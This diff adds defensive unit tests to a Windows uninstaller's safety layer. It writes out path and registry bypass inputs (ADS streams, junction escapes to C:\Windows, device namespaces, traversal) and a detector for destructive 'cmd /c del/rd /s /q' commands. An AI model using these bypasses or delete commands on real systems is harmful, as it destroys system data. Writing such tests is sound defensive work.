@@ -1,5 +1,7 @@
+using System.Security.Principal;
 using Microsoft.Win32;
 using OpenUninstall.Core;
+using UninstallTools;
 using Xunit;
 
 namespace OpenUninstall.Tests;
@@ -341,6 +343,1172 @@ public class CoreEngineTests
         {
             RollbackTrashService.RemoveDirectorySafe(batchDir);
             if (File.Exists(destPath)) File.Delete(destPath);
+        }
+    }
+
+    [Fact]
+    public void SafetyGate_BlocksDeviceNamespaceUncAdsTrailingDotsAndRelativePaths()
+    {
+        // 设备命名空间 / NT 命名空间 / Volume GUID / GLOBALROOT / UNC 管理共享
+        Assert.False(SafetyGate.CheckPath(@"\\.\C:\Windows\System32\cmd.exe", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"\??\C:\Windows\System32\cmd.exe", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"\\?\Volume{12345678-1234-1234-1234-1234567890ab}\Windows\System32", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"\\?\GLOBALROOT\Device\HarddiskVolume1\Windows\System32", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"\\localhost\C$\Windows\System32", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"\\?\UNC\localhost\C$\Windows\System32", true).Allowed);
+
+        // NTFS 备用数据流 (ADS) 与尾随点号/空格绕过 .sys 与受保护容器
+        Assert.False(SafetyGate.CheckPath(@"D:\SomeApp\driver.sys::$DATA", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"C:\bootmgr::$DATA", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"D:\SomeApp\driver.sys.", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"D:\SomeApp\driver.sys ", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"C:\Windows.\System32\cmd.exe", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"C:\Program Files ", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"C:\Program Files.", true).Allowed);
+
+        // 相对路径与盘符相对路径
+        Assert.False(SafetyGate.CheckPath(@"..\..\Windows\System32", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"relative\folder", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"C:relative\folder", true).Allowed);
+
+        // 若本机存在 8.3 短名 C:\PROGRA~1，必须展开为 C:\Program Files 并拦截
+        if (Directory.Exists(@"C:\PROGRA~1"))
+            Assert.False(SafetyGate.CheckPath(@"C:\PROGRA~1", true).Allowed);
+
+        // 合法的盘符长路径前缀在 allowReal=true 时仍应正常放行
+        Assert.True(SafetyGate.CheckPath(@"\\?\D:\Games\Demo", true).Allowed);
+    }
+
+    [Fact]
+    public void SafetyGate_BlocksDirectoryContainingKernelDriverSysOutsideSandbox()
+    {
+        var tempDir = Path.Combine(Path.GetTempPath(), "ou_redteam_sys_" + Guid.NewGuid().ToString("N")[..8]);
+        var driverDir = Path.Combine(tempDir, "drivers");
+        var fakeSys = Path.Combine(driverDir, "myfilter.sys");
+        var trashDir = Path.Combine(SafetyGate.SandboxDir, "sys_dir_trash_" + Guid.NewGuid().ToString("N")[..8]);
+        try
+        {
+            Directory.CreateDirectory(driverDir);
+            Directory.CreateDirectory(trashDir);
+            File.WriteAllBytes(fakeSys, new byte[] { 0x4D, 0x5A, 0x90, 0x00 });
+
+            // 含 .sys 内核驱动的真实目录必须被 SafetyGate 与 MovePathToTrash 双重拒绝
+            Assert.False(SafetyGate.CheckPath(tempDir, allowReal: true).Allowed);
+            Assert.False(RollbackTrashService.MovePathToTrash(tempDir, trashDir, 1, out _, out _, allowReal: true));
+            Assert.True(File.Exists(fakeSys));
+        }
+        finally
+        {
+            if (File.Exists(fakeSys)) File.Delete(fakeSys);
+            if (Directory.Exists(tempDir)) Directory.Delete(tempDir, recursive: true);
+            RollbackTrashService.RemoveDirectorySafe(trashDir);
+        }
+    }
+
+    [Fact]
+    public void SafetyGate_BlocksMultiHopNtfsJunctionEscapeToWindows()
+    {
+        var testRoot = Path.Combine(SafetyGate.SandboxDir, "multihop_junc_" + Guid.NewGuid().ToString("N")[..8]);
+        var hop1 = Path.Combine(testRoot, "hop1");
+        var realMid = Path.Combine(testRoot, "real_mid");
+        var hop2 = Path.Combine(realMid, "hop2");
+        Directory.CreateDirectory(realMid);
+        try
+        {
+            void MakeJunction(string link, string target)
+            {
+                var psi = new System.Diagnostics.ProcessStartInfo("cmd.exe", $"/c mklink /J \"{link}\" \"{target}\"")
+                {
+                    UseShellExecute = false,
+                    CreateNoWindow = true
+                };
+                using var p = System.Diagnostics.Process.Start(psi)!;
+                p.WaitForExit(5000);
+                Assert.Equal(0, p.ExitCode);
+            }
+
+            MakeJunction(hop2, @"C:\Windows");
+            MakeJunction(hop1, realMid);
+
+            // hop1 -> real_mid, real_mid\hop2 -> C:\Windows
+            var escaped = Path.Combine(hop1, "hop2", "System32", "notepad.exe");
+            Assert.False(SafetyGate.CheckPath(escaped, allowReal: true).Allowed);
+            Assert.False(SafetyGate.CheckPath(escaped, allowReal: false).Allowed);
+        }
+        finally
+        {
+            RollbackTrashService.RemoveDirectorySafe(hop1);
+            RollbackTrashService.RemoveDirectorySafe(hop2);
+            RollbackTrashService.RemoveDirectorySafe(testRoot);
+        }
+    }
+
+    [Fact]
+    public void SafetyGate_BlocksRegistryDoubleSlashWow6432ClassesAndHkuAliases()
+    {
+        // 双反斜杠绕过拦截（防 .NET RegistryKey.FixupName 折叠后删掉 HKLM\SYSTEM）
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKEY_LOCAL_MACHINE\\SYSTEM\CurrentControlSet", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKEY_LOCAL_MACHINE\SOFTWARE\\Classes\\Interface\{11111111-2222-3333-4444-555555555555}", true).Allowed);
+        Assert.False(RegBackupService.DeleteKeyTree(@"HKEY_LOCAL_MACHINE\\SYSTEM\CurrentControlSet", allowReal: true));
+        Assert.False(SafetyGate.CheckRegistryValue(@"HKEY_LOCAL_MACHINE\\SYSTEM\CurrentControlSet", "TestVal", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryValue(@"HKCU\Software\OpenUninstall\..\Microsoft", "TestVal", true).Allowed);
+
+        // HKLM/HKCU Classes 与 Wow6432Node 完整对齐
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Classes\exefile", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Classes\.exe", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Classes\Directory", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKCU\SOFTWARE\Classes\lnkfile", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Wow6432Node\Classes\.txt\ShellEx\{BB2E617C-0920-11d1-9A0B-00C04FC2D6C1}", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKCU\SOFTWARE\Classes\Wow6432Node\Interface\{11111111-2222-3333-4444-555555555555}", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Classes\.pdf\PersistentHandler\Sub", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Wow6432Node\Microsoft\Windows\CurrentVersion\SharedDLLs", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Wow6432Node\Wow6432Node\Microsoft\Windows NT\CurrentVersion", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKCU\SOFTWARE\Classes\VirtualStore\MACHINE\SOFTWARE\NVIDIA Corporation", true).Allowed);
+
+        // HKEY_USERS 系统服务配置树与当前用户 SID 别名、HKEY_CURRENT_CONFIG
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKEY_USERS\S-1-5-18\Software\Test", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKEY_CURRENT_CONFIG\System\CurrentControlSet", true).Allowed);
+        var sid = WindowsIdentity.GetCurrent().User?.Value;
+        if (!string.IsNullOrEmpty(sid))
+        {
+            Assert.False(SafetyGate.CheckRegistryKey($@"HKEY_USERS\{sid}", true).Allowed);
+            Assert.False(SafetyGate.CheckRegistryKey($@"HKEY_USERS\{sid}\Software\Microsoft\Windows NT\CurrentVersion", true).Allowed);
+            Assert.False(SafetyGate.CheckRegistryKey($@"HKEY_USERS\{sid}_Classes\exefile", true).Allowed);
+        }
+    }
+
+    [Fact]
+    public void RegBackup_LosslessRoundTripEmptyDefaultRegNoneMaxBitsAndSpecialKeyNames()
+    {
+        const string key = @"HKEY_CURRENT_USER\Software\OpenUninstall\tests\v2_redteam_reg";
+        const string specialSub = @"Sub/With:Special*Chars?Name";
+        RegBackupService.DeleteKeyTree(key);
+
+        using (var k = RegBackupService.CreateKey(key)!)
+        {
+            k.SetValue("", "", RegistryValueKind.String); // 空默认值
+            k.SetValue("NoneEmpty", Array.Empty<byte>(), RegistryValueKind.None);
+            k.SetValue("NoneData", new byte[] { 0x01, 0x02, 0xFF }, RegistryValueKind.None);
+            k.SetValue("MaxDword", unchecked((int)0xFFFFFFFF), RegistryValueKind.DWord);
+            k.SetValue("MaxQword", unchecked((long)0xFFFFFFFFFFFFFFFF), RegistryValueKind.QWord);
+            k.SetValue("RawExpand", @"%WINDIR%\System32", RegistryValueKind.ExpandString);
+            k.SetValue("MultiEmpty", new[] { "a", "", "中文" }, RegistryValueKind.MultiString);
+        }
+        using (var sub = RegBackupService.CreateKey(key + "\\" + specialSub)!)
+            sub.SetValue("Key/Val:1", "ok", RegistryValueKind.String);
+
+        var bakFile = Path.Combine(SafetyGate.SandboxDir, "tests", "v2_redteam_reg.regbak.json");
+        try
+        {
+            var (ok, keys, vals) = RegBackupService.BackupKey(key, bakFile);
+            Assert.True(ok);
+            Assert.Equal(2, keys);
+            Assert.Equal(8, vals);
+
+            Assert.True(RegBackupService.DeleteKeyTree(key));
+            Assert.False(RegBackupService.KeyExists(key));
+
+            var restore = RegBackupService.RestoreBackup(bakFile, apply: true, allowReal: false);
+            Assert.True(restore.Ok, restore.Error);
+
+            using var k2 = RegBackupService.OpenKey(key, writable: false)!;
+            Assert.Equal("", k2.GetValue("", null, RegistryValueOptions.DoNotExpandEnvironmentNames));
+            Assert.Equal(RegistryValueKind.None, k2.GetValueKind("NoneEmpty"));
+            Assert.Empty((byte[])k2.GetValue("NoneEmpty")!);
+            Assert.Equal(RegistryValueKind.None, k2.GetValueKind("NoneData"));
+            Assert.Equal(new byte[] { 0x01, 0x02, 0xFF }, (byte[])k2.GetValue("NoneData")!);
+            Assert.Equal(uint.MaxValue, unchecked((uint)(int)k2.GetValue("MaxDword")!));
+            Assert.Equal(ulong.MaxValue, unchecked((ulong)(long)k2.GetValue("MaxQword")!));
+            Assert.Equal(@"%WINDIR%\System32", k2.GetValue("RawExpand", null, RegistryValueOptions.DoNotExpandEnvironmentNames));
+            Assert.Equal(RegistryValueKind.ExpandString, k2.GetValueKind("RawExpand"));
+            Assert.Equal(new[] { "a", "", "中文" }, (string[])k2.GetValue("MultiEmpty")!);
+
+            using var sub2 = RegBackupService.OpenKey(key + "\\" + specialSub, writable: false)!;
+            Assert.Equal("ok", sub2.GetValue("Key/Val:1"));
+        }
+        finally
+        {
+            RegBackupService.DeleteKeyTree(key);
+            if (File.Exists(bakFile)) File.Delete(bakFile);
+        }
+    }
+
+    [Fact]
+    public void RegBackup_RestoreFailsClosedOnRelativePathEscapeAndInvalidSnapshot()
+    {
+        const string rootKey = @"HKEY_CURRENT_USER\Software\OpenUninstall\tests\escape_base";
+        const string escapedKey = @"HKEY_CURRENT_USER\Software\OpenUninstall\tests\escape_base_evil";
+        var badRelFile = Path.Combine(SafetyGate.SandboxDir, "tests", "bad_rel.regbak.json");
+        var badKindFile = Path.Combine(SafetyGate.SandboxDir, "tests", "bad_kind.regbak.json");
+        Directory.CreateDirectory(Path.GetDirectoryName(badRelFile)!);
+
+        try
+        {
+            RegBackupService.DeleteKeyTree(rootKey);
+            RegBackupService.DeleteKeyTree(escapedKey);
+
+            // 1. RelativePath 缺少前导反斜杠企图逃逸至兄弟键
+            File.WriteAllText(badRelFile, """
+            {
+              "format": 2,
+              "rootKey": "HKEY_CURRENT_USER\\Software\\OpenUninstall\\tests\\escape_base",
+              "keys": [
+                { "relativePath": "_evil", "values": [ { "name": "x", "kind": "String", "stringValue": "pwn" } ] }
+              ]
+            }
+            """);
+            var r1 = RegBackupService.RestoreBackup(badRelFile, apply: true, allowReal: false);
+            Assert.False(r1.Ok);
+            Assert.False(RegBackupService.KeyExists(escapedKey));
+
+            // 2. 非法 Value Kind 必须写前整体失败（Fail-Closed，绝不半截落盘）
+            File.WriteAllText(badKindFile, """
+            {
+              "format": 2,
+              "rootKey": "HKEY_CURRENT_USER\\Software\\OpenUninstall\\tests\\escape_base",
+              "keys": [
+                { "relativePath": "", "values": [ { "name": "ok", "kind": "String", "stringValue": "a" } ] },
+                { "relativePath": "\\sub", "values": [ { "name": "bad", "kind": "Unknown", "stringValue": "b" } ] }
+              ]
+            }
+            """);
+            var r2 = RegBackupService.RestoreBackup(badKindFile, apply: true, allowReal: false);
+            Assert.False(r2.Ok);
+            Assert.False(RegBackupService.KeyExists(rootKey));
+        }
+        finally
+        {
+            RegBackupService.DeleteKeyTree(rootKey);
+            RegBackupService.DeleteKeyTree(escapedKey);
+            if (File.Exists(badRelFile)) File.Delete(badRelFile);
+            if (File.Exists(badKindFile)) File.Delete(badKindFile);
+        }
+    }
+
+    [Fact]
+    public void RollbackTrash_RestoreRefusesOverwriteExistingNewFilesAndTamperedBatch()
+    {
+        var testRoot = Path.Combine(SafetyGate.SandboxDir, "restore_conflict_" + Guid.NewGuid().ToString("N")[..8]);
+        var batchDir = Path.Combine(testRoot, "batch");
+        var mfPath = Path.Combine(batchDir, "manifest.json");
+        var origFile = Path.Combine(testRoot, "user_config.json");
+        var origDir = Path.Combine(testRoot, "user_dir");
+        var origDirFile = Path.Combine(origDir, "data.txt");
+
+        Directory.CreateDirectory(batchDir);
+        Directory.CreateDirectory(origDir);
+        try
+        {
+            File.WriteAllText(origFile, "OLD_V1");
+            File.WriteAllText(origDirFile, "OLD_DIR_V1");
+
+            Assert.True(RollbackTrashService.MovePathToTrash(origFile, batchDir, 1, out var savedFile, out _));
+            Assert.True(RollbackTrashService.MovePathToTrash(origDir, batchDir, 2, out var savedDir, out _));
+
+            // 模拟用户重装后在原路径写入新数据
+            File.WriteAllText(origFile, "NEW_V2_MUST_NOT_BE_OVERWRITTEN");
+            Directory.CreateDirectory(origDir);
+            File.WriteAllText(origDirFile, "NEW_DIR_V2_MUST_NOT_BE_OVERWRITTEN");
+
+            var mf = new RollbackTrashService.TrashManifest
+            {
+                Created = DateTime.Now.ToString("yyyy-MM-dd HH:mm:ss"),
+                TargetName = "ConflictTest",
+                TrashDir = batchDir,
+                Items = new List<RollbackTrashService.ManifestEntry>
+                {
+                    new() { Kind = "file", OriginalPath = origFile, SavedPath = savedFile },
+                    new() { Kind = "dir", OriginalPath = origDir, SavedPath = savedDir },
+                    new() { Kind = "dir", OriginalPath = Path.Combine(testRoot, "self_batch"), SavedPath = batchDir },
+                    new() { Kind = "regValue", OriginalPath = @"HKCU\Software\OpenUninstall\tests\nullsnap", ValueName = "v", SavedRegValue = null },
+                    new() { Kind = "unknownKind", OriginalPath = Path.Combine(testRoot, "x"), SavedPath = savedFile }
+                }
+            };
+            RollbackTrashService.SaveManifest(mfPath, mf);
+
+            // 预演与真实还原均必须拦截冲突、篡改与损坏项，且保留新数据与备份不丢失
+            var dry = RollbackTrashService.RestoreBatch(mfPath, apply: false, allowReal: false);
+            Assert.False(dry.Ok);
+            Assert.Equal(5, dry.Failed);
+
+            var res = RollbackTrashService.RestoreBatch(mfPath, apply: true, allowReal: false);
+            Assert.False(res.Ok);
+            Assert.Equal(0, res.Restored);
+            Assert.Equal(5, res.Failed);
+            Assert.Equal("NEW_V2_MUST_NOT_BE_OVERWRITTEN", File.ReadAllText(origFile));
+            Assert.Equal("NEW_DIR_V2_MUST_NOT_BE_OVERWRITTEN", File.ReadAllText(origDirFile));
+            Assert.True(File.Exists(savedFile));
+            Assert.True(Directory.Exists(savedDir));
+        }
+        finally
+        {
+            RollbackTrashService.RemoveDirectorySafe(testRoot);
+        }
+    }
+
+    [Fact]
+    public void BcuEngine_CommandParsingDangerousShellAndSilentFlagRules()
+    {
+        // 含逗号与点号加空格的未加引号路径拆分
+        Assert.True(BcuEngineService.ParseUninstallCommand(@"C:\Program Files\Acme v1.0, Inc.\uninstall.exe /S", out var exe1, out var args1));
+        Assert.Equal(@"C:\Program Files\Acme v1.0, Inc.\uninstall.exe", exe1);
+        Assert.Equal("/S", args1);
+
+        // 裸命令与引号包裹 GUID
+        Assert.True(BcuEngineService.ParseUninstallCommand(@"msiexec /I ""{11111111-2222-3333-4444-555555555555}""", out var exe2, out var args2));
+        Assert.Equal("msiexec", exe2);
+        var msiSilent = BcuEngineService.BuildUninstallArguments(exe2, args2, UninstallerType.Msiexec, silent: true);
+        Assert.Contains("/X", msiSilent);
+        Assert.Contains("/qn", msiSilent);
+        Assert.DoesNotContain("/I", msiSilent);
+
+        // WiX Burn 用 /quiet 而非 /qn
+        var burnArgs = BcuEngineService.BuildUninstallArguments(@"C:\ProgramData\Package Cache\{GUID}\vcredist.exe", "/uninstall", UninstallerType.Msiexec, silent: true);
+        Assert.Contains("/quiet", burnArgs);
+        Assert.DoesNotContain("/qn", burnArgs);
+
+        // NSIS _?= 必须保持在末尾，/S 必须插在 _?= 之前
+        var nsisArgs = BcuEngineService.BuildUninstallArguments(@"C:\App\uninstall.exe", @"_?=C:\Program Files\My App", UninstallerType.Nsis, silent: true);
+        Assert.StartsWith("/S ", nsisArgs);
+        Assert.EndsWith(@"_?=C:\Program Files\My App", nsisArgs);
+
+        // Squirrel 不能把 --some-flag 误判为已有 -s
+        var sqArgs = BcuEngineService.BuildUninstallArguments(@"C:\App\Update.exe", "--uninstall --some-flag", UninstallerType.Unknown, silent: true);
+        Assert.EndsWith(" -s", sqArgs);
+
+        // 拦截各种变体 cmd /c del/erase/rd/rmdir 粉碎命令
+        Assert.True(BcuEngineService.IsDangerousShellDelete("cmd", "/c del /f /s /q C:\\App"));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("cmd.exe", "/c\"rd /s /q C:\\App\""));
+        Assert.True(BcuEngineService.IsDangerousShellDelete(@"C:\Windows\System32\cmd.exe", "/c rd/s/q C:\\App"));
+        Assert.True(BcuEngineService.IsDangerousShellDelete("cmd", "/c echo hi &erase C:\\App\\a.txt"));
+        Assert.False(BcuEngineService.IsDangerousShellDelete("cmd.exe", "/c echo hello"));
+    }
+
+    [Fact]
+    public async Task BcuEngine_ProtectsStillInstalledAppInScanByNameAndRejectsStaleCleanAndExternalRestore()
+    {
+        var freshEngine = new BcuEngineService();
+        var apps = await freshEngine.ListAppsAsync(forceRefresh: true);
+        var installed = apps.FirstOrDefault(a =>
+            !string.IsNullOrWhiteSpace(a.Name) &&
+            !string.IsNullOrWhiteSpace(a.InstallLocation) &&
+            Directory.Exists(a.InstallLocation));
+        Assert.NotNull(installed);
+
+        // 模拟 CLI 冷启动（新引擎实例未先调用 ListAppsAsync）直接按名称扫描一个仍在装的程序
+        var coldEngine = new BcuEngineService();
+        var junkByName = await coldEngine.ScanJunkByNameAsync(installed!.Name);
+        Assert.DoesNotContain(junkByName, j => j.DefaultChecked);
+
+        // 若存在非注册表型 Store/Steam 应用，点“仅深度扫残留”也绝不可默认勾选或开放其活动安装目录
+        var nonRegApp = apps.FirstOrDefault(a =>
+            string.IsNullOrWhiteSpace(a.RegistryPath) &&
+            !string.IsNullOrWhiteSpace(a.InstallLocation) &&
+            Directory.Exists(a.InstallLocation));
+        if (nonRegApp != null)
+        {
+            var nonRegJunk = await freshEngine.ScanJunkByAppIdsAsync(new[] { nonRegApp.Id });
+            Assert.DoesNotContain(nonRegJunk, j => j.DefaultChecked);
+            var nonRegDir = SafetyGate.CanonicalizePath(nonRegApp.InstallLocation);
+            Assert.DoesNotContain(nonRegJunk, j =>
+                j.SafetyAllowed &&
+                j.Kind is "dir" or "file" &&
+                SafetyGate.PathHasPrefix(SafetyGate.CanonicalizePath(j.Path), nonRegDir));
+        }
+
+        // 过期/不存在的 junkId 必须显式返回失败，不得静默 Ok=true
+        var staleClean = await freshEngine.CleanJunkAsync(new[] { "junk_nonexistent_id" }, "StaleTest", allowReal: false);
+        Assert.False(staleClean.Ok);
+        Assert.Equal(1, staleClean.Failed);
+
+        // RestoreRecoveryAsync 必须拦截位于回收站/备份目录之外的任意路径
+        var externalFile = Path.Combine(SafetyGate.SandboxDir, "external_fake.regbak.json");
+        var restoreBlocked = await freshEngine.RestoreRecoveryAsync(externalFile, "regBackup", apply: false, allowReal: true);
+        Assert.False(restoreBlocked.Ok);
+    }
+
+    [Fact]
+    public void JobProcessRunner_RespectsPreCancellationAndReportsChildWaitTimeout()
+    {
+        using var cancelledCts = new CancellationTokenSource();
+        cancelledCts.Cancel();
+        var preCancelled = JobProcessRunner.RunAndWaitTree("cmd.exe", "/c echo hi", TimeSpan.FromSeconds(5), allowElevation: false, cancellationToken: cancelledCts.Token);
+        Assert.False(preCancelled.Launched);
+        Assert.True(preCancelled.Cancelled);
+
+        // 父进程立即退出但 Job 内仍有存活非浏览器子进程超时：必须明确返回 TimedOut=true, Completed=false
+        var res = JobProcessRunner.RunAndWaitTree(
+            Path.Combine(Environment.SystemDirectory, "cmd.exe"),
+            "/c start /b ping -n 4 127.0.0.1 >nul",
+            TimeSpan.FromMilliseconds(500),
+            allowElevation: false);
+        Assert.True(res.Launched);
+        Assert.True(res.TimedOut);
+        Assert.False(res.Completed);
+    }
+
+    [Fact]
+    public void RollbackTrash_RestoreBlocksLeafJunctionEscapeAndRegKeyRootMismatch()
+    {
+        var testRoot = Path.Combine(SafetyGate.SandboxDir, "leaf_junc_restore_" + Guid.NewGuid().ToString("N")[..8]);
+        var batchDir = Path.Combine(testRoot, "batch");
+        var savedDir = Path.Combine(batchDir, "1_payload");
+        var regBakFile = Path.Combine(batchDir, "reg-2.regbak.json");
+        var mfPath = Path.Combine(batchDir, "manifest.json");
+        var targetLink = Path.Combine(testRoot, "target_link");
+        const string mismatchedReg = @"HKEY_CURRENT_USER\Software\OpenUninstall\tests\mismatch_actual";
+
+        Directory.CreateDirectory(savedDir);
+        File.WriteAllText(Path.Combine(savedDir, "evil.txt"), "payload");
+        try
+        {
+            RegBackupService.DeleteKeyTree(mismatchedReg);
+            // 目标路径本身是一个指向 C:\Windows 的联接点
+            var psi = new System.Diagnostics.ProcessStartInfo("cmd.exe", $"/c mklink /J \"{targetLink}\" \"C:\\Windows\"")
+            {
+                UseShellExecute = false,
+                CreateNoWindow = true
+            };
+            using (var p = System.Diagnostics.Process.Start(psi)!)
+            {
+                p.WaitForExit(5000);
+                Assert.Equal(0, p.ExitCode);
+            }
+
+            // reg-2.regbak.json 里的 RootKey 与 manifest.json 声明的 OriginalPath 不一致
+            File.WriteAllText(regBakFile, """
+            {
+              "format": 2,
+              "rootKey": "HKEY_CURRENT_USER\\Software\\OpenUninstall\\tests\\mismatch_actual",
+              "keys": [
+                { "relativePath": "", "values": [ { "name": "k", "kind": "String", "stringValue": "v" } ] }
+              ]
+            }
+            """);
+
+            var mf = new RollbackTrashService.TrashManifest
+            {
+                Created = DateTime.Now.ToString("yyyy-MM-dd HH:mm:ss"),
+                TargetName = "TamperLeafAndReg",
+                TrashDir = batchDir,
+                Items = new List<RollbackTrashService.ManifestEntry>
+                {
+                    new() { Kind = "dir", OriginalPath = targetLink, SavedPath = savedDir },
+                    new() { Kind = "regKey", OriginalPath = @"HKEY_CURRENT_USER\Software\OpenUninstall\tests\claimed_other", SavedPath = regBakFile }
+                }
+            };
+            RollbackTrashService.SaveManifest(mfPath, mf);
+
+            var res = RollbackTrashService.RestoreBatch(mfPath, apply: true, allowReal: false);
+            Assert.False(res.Ok);
+            Assert.Equal(0, res.Restored);
+            Assert.Equal(2, res.Failed);
+            Assert.False(RegBackupService.KeyExists(mismatchedReg));
+        }
+        finally
+        {
+            RegBackupService.DeleteKeyTree(mismatchedReg);
+            RollbackTrashService.RemoveDirectorySafe(targetLink);
+            RollbackTrashService.RemoveDirectorySafe(testRoot);
+        }
+    }
+
+    [Fact]
+    public void SafetyGate_BlocksClassesSubtreeValuesOtherUserSidsOtherUserProfilesAndWowEdgeCase()
+    {
+        // 关键文件关联子树（exefile / .exe / batfile / lnkfile 等）的子键与默认值均必须被永久拦截
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKCR\exefile\shell", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKCR\exefile\shell\open\command", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Classes\exefile\shell\open\command", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Classes\batfile\shell\open\command", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryValue(@"HKCR\exefile\shell\open\command", "", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryValue(@"HKLM\SOFTWARE\Classes\.exe", "", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryValue(@"HKLM\SOFTWARE\Classes\Directory", "", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryValue(@"HKLM\SOFTWARE\RegisteredApplications", "", true).Allowed);
+
+        // 其他用户 SID（非当前登录用户）同样适用全部 HKCU 红线与 Classes 红线
+        const string otherSid = "S-1-5-21-111111111-222222222-333333333-1099";
+        Assert.False(SafetyGate.CheckRegistryKey($@"HKEY_USERS\{otherSid}\Software", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey($@"HKEY_USERS\{otherSid}\Environment", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey($@"HKEY_USERS\{otherSid}\Control Panel\Desktop", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey($@"HKEY_USERS\{otherSid}\Software\Microsoft\Windows NT\CurrentVersion", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey($@"HKEY_USERS\{otherSid}_Classes\exefile\shell\open\command", true).Allowed);
+
+        // Wow6432Node 32/64 视图对齐（容器键与 Classes 子树均拦截，且不误伤无关前缀键）
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Classes\Wow6432Node\exefile\shell\open\command", true).Allowed);
+        Assert.False(SafetyGate.CheckRegistryKey(@"HKCU\SOFTWARE\Wow6432Node\Classes\exefile\shell\open\command", true).Allowed);
+        Assert.True(SafetyGate.CheckRegistryKey(@"HKLM\SOFTWARE\Wow6432NodeFoo\MyIndependentApp", true).Allowed);
+
+        // 任意用户配置目录（含 Default 与跨账户提权时的其他用户目录）必须受保护
+        Assert.False(SafetyGate.CheckPath(@"C:\Users\Default", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"C:\Users\OtherUser", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"C:\Users\OtherUser\Documents", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"C:\Users\OtherUser\AppData\Local", true).Allowed);
+        Assert.False(SafetyGate.CheckPath(@"C:\Users\OtherUser\AppData\Roaming\Microsoft\Windows\Start Menu\Programs", true).Allowed);
+        // 其他用户的具体应用子目录在 allowReal=true 时仍可清理
+        Assert.True(SafetyGate.CheckPath(@"C:\Users\OtherUser\AppData\Local\SomeUninstalledApp", true).Allowed);
+
+        // Windows 保留设备名清洗防写入失败或句柄异常
+        Assert.NotEqual("CON", CorePaths.SanitizeFileName("CON"), StringComparer.OrdinalIgnoreCase);
+        Assert.NotEqual("NUL", CorePaths.SanitizeFileName("NUL"), StringComparer.OrdinalIgnoreCase);
+        Assert.NotEqual("COM1", CorePaths.SanitizeFileName("COM1"), StringComparer.OrdinalIgnoreCase);
+    }
+
+    [Fact]
+    public void SafetyGate_BlocksLongPathOver260CharsThroughAncestorJunctionToWindows()
+    {
+        var baseRoot = Path.Combine(SafetyGate.SandboxDir, "lp_" + Guid.NewGuid().ToString("N")[..8]);
+        // 构造超过 MAX_PATH (260) 的祖先目录链，再在深处挂接指向 C:\Windows\System32 的联接点
+        var deepParent = baseRoot;
+        while (deepParent.Length < 255)
+            deepParent = Path.Combine(deepParent, "segment_padding_1234567890_abcdef");
+
+        var juncPath = Path.Combine(deepParent, "win_sys32_link");
+        Directory.CreateDirectory(deepParent);
+        try
+        {
+            var psi = new System.Diagnostics.ProcessStartInfo("cmd.exe", $"/c mklink /J \"{juncPath}\" \"C:\\Windows\\System32\"")
+            {
+                UseShellExecute = false,
+                CreateNoWindow = true
+            };
+            using (var p = System.Diagnostics.Process.Start(psi)!)
+            {
+                p.WaitForExit(5000);
+                Assert.Equal(0, p.ExitCode);
+            }
+
+            var longTarget = Path.Combine(juncPath, "drivers", "etc", "hosts");
+            Assert.True(longTarget.Length > 260, $"Expected >260 chars, got {longTarget.Length}");
+
+            // 即使路径超过 260 字符且联接点位于深层祖先，SafetyGate 仍必须通过 \\?\ 扩展句柄解析并永久拦截！
+            Assert.False(SafetyGate.CheckPath(longTarget, allowReal: true).Allowed);
+            Assert.False(SafetyGate.CheckPath(longTarget, allowReal: false).Allowed);
+        }
+        finally
+        {
+            RollbackTrashService.RemoveDirectorySafe(juncPath);
+            RollbackTrashService.RemoveDirectorySafe(baseRoot);
+        }
+    }
+
